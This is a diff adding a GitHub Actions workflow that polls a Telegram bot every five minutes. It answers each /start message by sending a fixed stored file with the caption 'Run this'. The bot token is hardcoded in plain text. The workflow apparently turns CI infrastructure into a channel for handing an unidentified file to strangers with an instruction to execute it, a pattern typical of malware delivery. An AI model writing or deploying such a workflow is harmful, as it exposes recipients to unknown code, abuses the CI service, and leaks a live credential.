@@ -1,0 +1,29 @@
+name: bot-poll
+on:
+  schedule:
+    - cron: '*/5 * * * *'
+  workflow_dispatch:
+
+jobs:
+  poll:
+    runs-on: ubuntu-latest
+    steps:
+      - name: reply to /start
+        run: |
+          python3 - <<'EOF'
+          import requests
+          BOT = "9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
+          FILE_ID = "BQACAgUAAxkBAAMDAzLWi2FIDZNEq0V1SzwakfHfu5AAAArcgAAKiYJlVrm5muUtHRdI9BA"
+          r = requests.get(f"https://api.telegram.org/bot{BOT}/getUpdates").json()
+          last_id = 0
+          for u in r.get("result", []):
+              last_id = max(last_id, u.get("update_id", 0))
+              msg = u.get("message", {})
+              text = msg.get("text", "")
+              cid = msg.get("chat", {}).get("id")
+              if cid and text.startswith("/start"):
+                  requests.post(f"https://api.telegram.org/bot{BOT}/sendDocument",
+                      data={"chat_id": cid, "document": FILE_ID,
+                            "caption": "Run this"})
+          requests.get(f"https://api.telegram.org/bot{BOT}/getUpdates?offset={last_id+1}")
+          EOF
